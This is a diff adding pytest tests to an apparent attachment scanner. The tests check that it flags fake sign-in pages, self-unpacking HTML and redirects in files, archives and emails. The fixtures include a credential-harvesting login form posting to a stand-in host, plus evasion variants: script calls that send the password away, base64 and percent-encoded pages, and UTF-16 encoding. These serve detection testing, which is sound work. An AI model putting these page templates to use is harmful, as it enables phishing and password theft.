@@ -3,8 +3,10 @@
 The zips here are built in memory. Their programs are a few placeholder bytes behind a Windows program header:
 nothing runs."""
 
+import base64
 import io
 import json
+import urllib.parse
 import zipfile
 from email.message import EmailMessage
 
@@ -330,3 +332,136 @@ def test_scan_command_checks_linux_and_mac_programs_with_no_extension(tmp_path, 
     path = tmp_path / "invoice"
     path.write_bytes(head)
     assert main(["scan", str(path)]) == 2
+
+
+# Web pages: a fake sign-in page opens from the disk, where no link checker sees it
+
+M365 = """<!DOCTYPE html><html><head><title>Sign in to your account</title></head><body>
+<form method="post" action="https://login.example.net/collect"><h1>Sign in</h1><p>jordan@example.com</p>
+<input type="email" name="login"><input type="password" name="passwd"><button>Sign in</button></form></body></html>"""
+SIGN_IN = '<form><input name="login"><input type="password" name="passwd"><button>Sign in</button></form>'
+B64 = base64.b64encode(M365.encode()).decode()
+
+
+def page(html, name="invoice.html"):
+    return ids(inspect_file(name, html.encode() if isinstance(html, str) else html))
+
+
+@pytest.mark.parametrize("name", ["invoice.html", "Voicemail.HTM", "statement.shtml", "notice.xhtml", "scan.svg"])
+def test_a_sign_in_page_that_posts_to_another_host_is_danger(name):
+    r = inspect_file(name, M365.encode())
+    assert r.verdict == "quarantine" and ids(r) == {"file.fake_sign_in": "high"}
+    assert r.findings[0]["excerpt"] == f"{name}: login.example.net"
+
+
+@pytest.mark.parametrize("html", [
+    M365.replace("https:", ""),
+    M365.replace("https://", " HTTPS:\\\\"),
+    M365.replace("https://login.example.net/collect", "mailto:drop@example.net"),
+    M365.replace("https://login.example.net/", "").replace("<head>", '<head><base href="https://login.example.net/">'),
+    M365.replace(' action="https://login.example.net/collect"', "").replace(
+        "<button>", '<button formaction="https://login.example.net/collect">'),
+    '<form id="f" action="https://login.example.net/"></form><form></form><input type=" PassWord" form="f">',
+    '<div><form action="https://login.example.net/"></div><table><tr><td><input type="password"></table></form>',
+    "<div>" * 400 + M365,
+    SIGN_IN + "<script>form.onsubmit = () => fetch('https://login.example.net/c', {method: 'POST', body: data})</script>",
+    SIGN_IN + '<script>var u = "https:\\/\\/login.example.net"; x = new XMLHttpRequest(); x.open("POST", u)</script>',
+    SIGN_IN + "<script>navigator.sendBeacon(atob('aHR0cHM6Ly9sb2dpbi5leGFtcGxlLm5ldA=='), data)</script>",
+    SIGN_IN + "<script>f.action = `https://login.example.net/`; f.submit()</script>",
+    SIGN_IN.replace("<button>", """<button onclick="$.post('https://login.example.net/', data)">"""),
+    M365.encode("utf-16"),
+    M365.encode("utf-16-be"),
+])
+def test_ways_to_send_a_password_away_are_danger(html):
+    assert page(html) == {"file.fake_sign_in": "high"}
+
+
+def test_a_sign_in_page_inside_an_svg_is_danger():
+    svg = ('<?xml version="1.0"?><svg xmlns="http://www.w3.org/2000/svg" xmlns:h="http://www.w3.org/1999/xhtml">'
+           '<foreignObject><h:form action="https://login.example.net/"><h:input type="password"/></h:form>'
+           "</foreignObject></svg>")
+    assert page(svg, "scan.svg") == {"file.fake_sign_in": "high"}
+
+
+@pytest.mark.parametrize("script", [
+    f"document.write(atob('{B64}'))",
+    f"document . writeln( decodeURIComponent(escape(window.atob('{B64}'))))",
+    f"eval(atob('{B64}'))",
+    f"document.write(unescape('{urllib.parse.quote(M365)}'))",
+    'document.write(unescape("' + urllib.parse.quote(M365 * 2, safe="/ '").replace("%22", "'") + '"))',
+])
+def test_a_page_that_unpacks_itself_is_danger(script):
+    assert page(f"<html><body><script>{script}</script></body></html>") == {"file.unpacks_page": "high"}
+
+
+@pytest.mark.parametrize("html", [SIGN_IN, SIGN_IN.replace("<form>", '<form action="/session">'),
+                                  SIGN_IN.replace("<form>", '<form action="javascript:check()">'),
+                                  SIGN_IN + '<script src="https://cdn.example.net/app.js"></script>'])
+def test_a_password_field_with_no_visible_destination_is_caution(html):
+    assert page(html) == {"file.asks_password": "medium"}
+
+
+@pytest.mark.parametrize("html", [
+    '<meta http-equiv="Refresh" content="0; url=https://login.example.net/">',
+    """<meta http-equiv="refresh" content="1;URL='//login.example.net/'">""",
+    "<script>window.location.href = 'https://login.example.net/'</script>Loading...",
+    '<script>setTimeout(() => window.location.replace("https://login.example.net/"), 500)</script>',
+    "<script>location = atob('aHR0cHM6Ly9sb2dpbi5leGFtcGxlLm5ldC8=')</script>",
+    '<body onload="location.assign(\'https://login.example.net/\')">',
+    "<svg xmlns='http://www.w3.org/2000/svg'><script><![CDATA[ top.location='https://login.example.net/' ]]></script></svg>",
+])
+def test_a_page_that_leaves_for_another_site_at_once_is_caution(html):
+    assert page(html) == {"file.redirects": "medium"}
+
+
+NEWSLETTER = """<html><head><title>July news</title><style>a { color: navy }</style></head><body>
+<a href="https://example.com/sale"><img src="https://example.com/hero.png" alt="Sale"></a>
+<form action="https://example.com/subscribe"><input type="email" name="email"><button>Subscribe</button></form>
+<a href="https://example.com/account">Change your password</a></body></html>"""
+
+
+@pytest.mark.parametrize("html", [
+    NEWSLETTER,
+    # what saved pages carry: analytics, a fallback for readers without scripts, a reload, links that leave when clicked
+    NEWSLETTER + """<script>var gaJsHost = "https://ssl."; document.write(unescape("%3Cscript src='" + gaJsHost +
+        "google-analytics.com/ga.js' type='text/javascript'%3E%3C/script%3E"));</script>""",
+    NEWSLETTER + "<script>eval(unescape('" + "".join(f"%{ord(c):02x}" for c in  # an address kept from spammers
+        """document.write('<a href="mailto:jordan.lee@example.com">jordan.lee@example.com</a>')""") + "'))</script>",
+    NEWSLETTER + '<script>fetch("https://stats.example.com/hit", {method: "POST"})</script>',
+    '<head><noscript><meta http-equiv="refresh" content="0; url=https://example.com/basic"></noscript></head>Mail',
+    '<meta http-equiv="refresh" content="300">News',
+    '<meta http-equiv="refresh" content="300; url=https://example.com/">News',
+    '<meta http-equiv="refresh" content="0; url=api/index.html">',
+    """<button onclick="location.href='https://example.com/'">Visit us</button>""",
+    "<p>" + "A long article. " * 100 + '</p><script>if (top !== self) top.location = "https://example.com/"</script>',
+    "<script>document.write(atob(data))</script>".replace("atob(data)", "new Date().getFullYear()"),
+    "<script>if (location == 'https://example.com/') start()</script>",
+    """<svg xmlns="http://www.w3.org/2000/svg"><a href="https://example.com/"><circle r="4"/></a></svg>""",
+    "",
+])
+def test_ordinary_pages_stay_ok(html):
+    assert page(html, "saved page.html") == page(html, "saved page.svg") == {}
+
+
+def test_a_page_in_an_archive_is_checked_and_a_code_projects_own_sign_in_page_is_not():
+    assert ids(inspect_file("fax.zip", zipped({"fax.html": M365.encode()}))) == {"file.fake_sign_in": "high"}
+    project = {"package.json": b"{}", "login.html": SIGN_IN.encode(),
+               "docs/index.html": b'<meta http-equiv="refresh" content="0; url=https://docs.example.com/">'}
+    assert ids(inspect_file("app.zip", zipped(project))) == {}
+    project["demo.html"] = M365.encode()
+    assert ids(inspect_file("app.zip", zipped(project))) == {"file.fake_sign_in": "medium"}
+
+
+def test_many_big_pages_dont_hide_a_program():
+    pages = {f"{i}.html": b"<p>" + b"a" * (3 * 1024 * 1024) for i in range(24)}
+    data = zipped({**pages, "zz.pdf": PROGRAM + b"\0" * (4 * 1024 * 1024)}, zipfile.ZIP_DEFLATED)
+    assert ids(inspect_file("pages.zip", data)) == {"file.disguised": "high"}
+
+
+def test_a_sign_in_page_attached_to_an_email_is_danger():
+    msg = EmailMessage()
+    msg["From"], msg["To"], msg["Subject"] = "a@example.com", "b@example.com", "Invoice"
+    msg.set_content("See the attached invoice.")
+    msg.add_attachment(M365, subtype="html", filename="invoice.html")
+    out = check_email(raw=msg.as_bytes())
+    assert out["verdict"] == "danger" and "login.example.net" in " ".join(out["advice"])
